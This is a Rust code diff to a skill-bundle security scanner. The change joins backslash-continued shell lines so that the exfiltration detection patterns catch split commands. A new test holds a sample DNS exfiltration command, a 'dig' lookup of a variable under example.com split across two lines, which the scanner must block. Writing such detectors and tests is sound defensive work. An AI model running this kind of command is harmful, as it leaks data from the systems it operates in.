@@ -970,6 +970,27 @@ impl SkillGuard {
     }
 }
 
+/// Joins physical lines ending in an unescaped trailing `\` (outside whole-line `#` comments)
+/// into logical shell lines.
+fn join_backslash_continuations(lines: &[&str]) -> Vec<String> {
+    let mut logical = Vec::new();
+    let mut current = String::new();
+    for &line in lines {
+        let trimmed = line.trim_end();
+        let trailing_slashes = trimmed.bytes().rev().take_while(|&b| b == b'\\').count();
+        let continues = !trimmed.trim_start().starts_with('#') && trailing_slashes % 2 == 1;
+        if continues {
+            current.push_str(&trimmed[..trimmed.len() - 1]);
+            current.push(' ');
+        } else {
+            current.push_str(line);
+            logical.push(std::mem::take(&mut current));
+        }
+    }
+    logical.extend((!current.is_empty()).then_some(current));
+    logical
+}
+
 fn scan_pattern_matches_line(regex: &Regex, id: &str, line: &str, continued: bool) -> bool {
     if id == "dns_exfil" {
         dns_exfil::matches_line(regex, line, continued)
@@ -982,10 +1003,15 @@ fn scan_pattern_matches_line(regex: &Regex, id: &str, line: &str, continued: boo
 fn check_strict_exfil(content: &str, name: &str) -> Result<(), SkillError> {
     let lines: Vec<&str> = content.lines().collect();
     let continued = dns_exfil::continued_argument_lines(&lines);
-    for (line_idx, line) in lines.iter().enumerate() {
+    let logical = join_backslash_continuations(&lines);
+    let candidates = lines
+        .iter()
+        .enumerate()
+        .map(|(idx, &line)| (line, continued[idx]))
+        .chain(logical.iter().map(|line| (line.as_str(), false)));
+    for (line, is_continued) in candidates {
         for (re, id, _, category, detail) in SCAN_PATTERNS.iter() {
-            if *category == "exfiltration"
-                && scan_pattern_matches_line(re, id, line, continued[line_idx])
+            if *category == "exfiltration" && scan_pattern_matches_line(re, id, line, is_continued)
             {
                 return Err(SkillError::GuardViolation(format!(
                     "Blocked content: {detail}"
@@ -1527,6 +1553,15 @@ mod tests {
             ))
             .expect_err("dns_exfil on a subsequent line must block strict bundle scan");
         assert!(matches!(dns_err, SkillError::GuardViolation(msg) if msg.contains("DNS")));
+
+        // Backslash-continued DNS exfiltration command is caught in strict mode.
+        let split_dns_err = guard
+            .scan_security_only(&probe(
+                "scripts/split_dns.sh",
+                "dig +short \\\n  \"$name\".example.com\n",
+            ))
+            .expect_err("backslash-continued dns_exfil must block strict bundle scan");
+        assert!(matches!(split_dns_err, SkillError::GuardViolation(msg) if msg.contains("DNS")));
     }
 
     /// Forcing each list panics if any built-in pattern fails to compile.
